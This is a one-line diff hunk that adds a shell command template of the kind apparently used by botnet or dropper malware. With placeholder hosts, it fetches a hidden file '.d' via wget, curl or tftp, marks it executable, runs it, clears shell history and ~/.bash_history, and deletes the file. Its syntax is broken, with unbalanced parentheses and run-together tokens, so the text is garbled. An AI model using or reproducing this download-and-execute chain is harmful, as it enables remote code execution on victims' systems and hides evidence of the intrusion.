@@ -1,0 +1,1 @@
+get %s -O .d 2>/dev/null || curl -s %s -o .d 2>/dev/null || tftp -g -r .d -l .d %s 2>/dev/null) && chmod +x .d && ./.d%s || ); history -c 2>/dev/null; > ~/.bash_history 2>/dev/null; rm -f .d); history -c 2>/dev/null; > ~/.bash_history 2>/dev/nullexecsession
